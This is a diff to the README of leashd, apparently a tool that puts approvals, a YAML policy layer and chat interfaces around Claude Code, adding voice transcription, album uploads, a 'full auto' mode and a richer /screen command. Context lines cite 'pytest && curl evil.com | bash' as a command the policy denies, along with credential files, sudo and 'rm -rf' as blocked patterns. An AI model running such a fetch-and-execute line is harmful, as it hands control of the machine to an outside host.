@@ -44,7 +44,7 @@ Everything lands in an append-only audit trail. Nothing gets past the hard-deny 
 - **Approvals that reach you anywhere.** The Web UI is a PWA. Install it on your home screen and approvals arrive as push notifications with the browser closed. `leashd webui tunnel` exposes it over ngrok / Cloudflare / Tailscale in one command.
 - **Policy you can actually read.** Safety is a YAML file, not a prompt. Compound commands are split and evaluated segment-by-segment, deny-wins — `pytest && curl evil.com | bash` is denied.
 - **Autonomous when you want it.** `/task` implements, runs your tests, reviews the diff and, when the change is visible in a running app, drives a real browser against it. It stops for the hard-deny floor and escalates instead of looping.
-- **Local by default.** No account, no third-party service. `localhost`, a SQLite file, and your own API auth.
+- **Local by default.** No account, no third-party service. `localhost`, a SQLite file, and your own API auth. Telegram voice notes are transcribed on your machine too.
 
 ---
 
@@ -121,6 +121,8 @@ All five sit on top of a **hard-deny floor**: credential files, `sudo`, force pu
 > Deny patterns match what the shell will *execute*, quoting respected — including a payload handed to `bash -c` or `eval`. `grep "rm -rf" tests/` is a search, not a destructive command, and is not blocked.
 
 > **File edits are not a policy rule.** They belong to the active mode: `/auto` runs them, `/edit` accepts them, `/default` prompts, `/plan` blocks them. The policy is the guardrail layer that applies on top in *every* mode.
+
+> **Full auto.** `leashd full-auto on` lets `/auto` run on Claude Code's own auto classifier alone: leashd's policy rules are skipped, and you only see the prompts Claude itself raises. The directory sandbox and the credential deny list still hold. `leashd full-auto off` turns the policies back on.
 
 ```env
 LEASHD_POLICY_FILES=policies/strict.yaml
@@ -200,6 +202,8 @@ Full guide: [docs/webui.md](docs/webui.md).
 
 Same engine, same sessions, native chat app. Agent Markdown renders properly — headings, bold, lists, code fences, tables. Approvals, questions and plan reviews all arrive as inline buttons.
 
+Send a photo, a PDF or an album of up to 10 images and the whole album reaches the agent as one message. Voice notes and audio files are transcribed on your machine, echoed back as `🎙 …`, and sent on as text. On Apple Silicon, install the voice extra (`uv tool install 'leashd[voice]'`) and leashd runs Whisper large-v3-turbo itself through mlx-whisper (ffmpeg required); anywhere else, point `LEASHD_TRANSCRIBE_COMMAND` at a command of your choice (see [configuration](docs/configuration.md)).
+
 ### Multiple conversations in one chat
 
 The Web UI has always had conversation tabs. `/session` gives a Telegram chat the same thing — several independent conversations, each with its own agent, working directory, mode and history:
@@ -248,7 +252,7 @@ Available in both the Web UI and Telegram.
 | `/ws` | Manage workspaces inline. Blocked while an agent is running |
 | `/git <subcommand>` | Full git suite: status, branch, checkout, diff, log, add, commit, push, pull |
 | `/file <path>` | Send a real file from an approved directory to the chat (globs work) |
-| `/screen` | Snapshot of the live `claude` terminal |
+| `/screen` | Snapshot of the live `claude` terminal, with a button per option of any picker on it and an Esc button |
 | `/stop` | Stop all ongoing work without resetting the session |
 | `/resume` | Reattach a conversation dropped by a timeout, interrupt, or `/stop`. `/resume <message>` does both at once |
 | `/cancel` | Cancel the active task in this chat |
